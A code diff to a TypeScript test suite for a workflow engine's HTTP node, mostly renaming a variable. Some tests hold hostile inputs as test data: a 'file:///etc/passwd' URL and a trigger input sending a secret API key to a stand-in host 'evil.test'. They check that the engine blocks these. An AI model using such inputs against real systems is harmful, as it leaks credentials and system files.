@@ -7,25 +7,25 @@ const signal = () => new AbortController().signal;
 describe("HTTP node", () => {
   it("fetches the rendered URL and returns the body", async () => {
     const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("page body", { status: 200 }));
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [node("t", "trigger"), node("h", "http", { url: "{{input}}/x" }), node("o", "output")],
       [edge("t", "h"), edge("h", "o")],
     );
-    await runWorkflow({ workflow, triggerInput: "https://example.test", report: r.emit, signal: signal() });
+    await runWorkflow({ workflow, triggerInput: "https://example.test", report: recorded.emit, signal: signal() });
     expect(String(fetchMock.mock.calls[0][0])).toBe("https://example.test/x");
-    expect(r.end().outputs.o).toBe("page body");
+    expect(recorded.end().outputs.o).toBe("page body");
     fetchMock.mockRestore();
   });
 
   it("rejects URLs that aren't http or https", async () => {
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [node("t", "trigger"), node("h", "http", { url: "file:///etc/passwd" })],
       [edge("t", "h")],
     );
-    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
-    expect(r.end().error).toMatch(/must start with http/);
+    await runWorkflow({ workflow, triggerInput: "", report: recorded.emit, signal: signal() });
+    expect(recorded.end().error).toMatch(/must start with http/);
   });
 
   it("sends secrets to the service but never shows them in events", async () => {
@@ -33,7 +33,7 @@ describe("HTTP node", () => {
     const fetchMock = vi
       .spyOn(globalThis, "fetch")
       .mockResolvedValue(new Response("nope", { status: 500, statusText: "Boom" }));
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [
         node("t", "trigger"),
@@ -45,10 +45,10 @@ describe("HTTP node", () => {
       [edge("t", "h")],
     );
 
-    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
+    await runWorkflow({ workflow, triggerInput: "", report: recorded.emit, signal: signal() });
     expect(String(fetchMock.mock.calls[0][0])).toBe("https://api.test/?key=s3cret-value");
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe("s3cret-value");
-    expect(JSON.stringify(r.events)).not.toContain("s3cret-value");
+    expect(JSON.stringify(recorded.events)).not.toContain("s3cret-value");
     delete process.env.SECRET_API_KEY;
     fetchMock.mockRestore();
   });
@@ -58,7 +58,7 @@ describe("HTTP node", () => {
     // fetches {{input}}, and have the secret sent to them.
     process.env.SECRET_API_KEY = "s3cret-value";
     const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [
         node("t", "trigger"),
@@ -75,7 +75,7 @@ describe("HTTP node", () => {
     await runWorkflow({
       workflow,
       triggerInput: "https://evil.test/?k={{secret.API_KEY}}",
-      report: r.emit,
+      report: recorded.emit,
       signal: signal(),
     });
     const [url, init] = fetchMock.mock.calls[0];
@@ -92,7 +92,7 @@ describe("HTTP node", () => {
   it("keeps headers valid JSON when a secret has quotes in it", async () => {
     process.env.SECRET_API_KEY = 'a"b\\c';
     const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [
         node("t", "trigger"),
@@ -101,7 +101,7 @@ describe("HTTP node", () => {
       [edge("t", "h")],
     );
 
-    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
+    await runWorkflow({ workflow, triggerInput: "", report: recorded.emit, signal: signal() });
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe('a"b\\c');
     delete process.env.SECRET_API_KEY;
     fetchMock.mockRestore();
@@ -111,13 +111,13 @@ describe("HTTP node", () => {
     const fetchMock = vi
       .spyOn(globalThis, "fetch")
       .mockResolvedValue(new Response("nope", { status: 404, statusText: "Not Found" }));
-    const r = recorder();
+    const recorded = recorder();
     const workflow = makeWorkflow(
       [node("t", "trigger"), node("h", "http", { url: "https://example.test" })],
       [edge("t", "h")],
     );
-    await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
-    expect(r.end().error).toMatch(/HTTP 404/);
+    await runWorkflow({ workflow, triggerInput: "", report: recorded.emit, signal: signal() });
+    expect(recorded.end().error).toMatch(/HTTP 404/);
     fetchMock.mockRestore();
   });
 });
@@ -129,27 +129,27 @@ it("converts HTML responses to text when asked", async () => {
       new Response("<html><title>T</title><p>Body</p></html>", { headers: { "content-type": "text/html" } }),
     );
 
-  const r = recorder();
+  const recorded = recorder();
   const workflow = makeWorkflow(
     [node("t", "trigger"), node("h", "http", { url: "https://x.test", extractText: true }), node("o", "output")],
     [edge("t", "h"), edge("h", "o")],
   );
-  await runWorkflow({ workflow, triggerInput: "", report: r.emit, signal: signal() });
-  expect(r.end().outputs.o).toBe("T\n\nBody");
+  await runWorkflow({ workflow, triggerInput: "", report: recorded.emit, signal: signal() });
+  expect(recorded.end().outputs.o).toBe("T\n\nBody");
   fetchMock.mockRestore();
 });
 
 it("marks HTTP responses that were too long as cut", async () => {
   const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("x".repeat(600_000)));
-  const r = recorder();
+  const recorded = recorder();
   await runWorkflow({
     workflow: makeWorkflow([node("t", "trigger"), node("h", "http", { url: "https://x.test" })], [edge("t", "h")]),
     triggerInput: "",
-    report: r.emit,
+    report: recorded.emit,
     signal: signal(),
   });
 
-  const end = r.events.find((e) => e.type === "node-end" && e.nodeId === "h") as unknown as {
+  const end = recorded.events.find((e) => e.type === "node-end" && e.nodeId === "h") as unknown as {
     output: string;
     meta: Record<string, unknown>;
   };
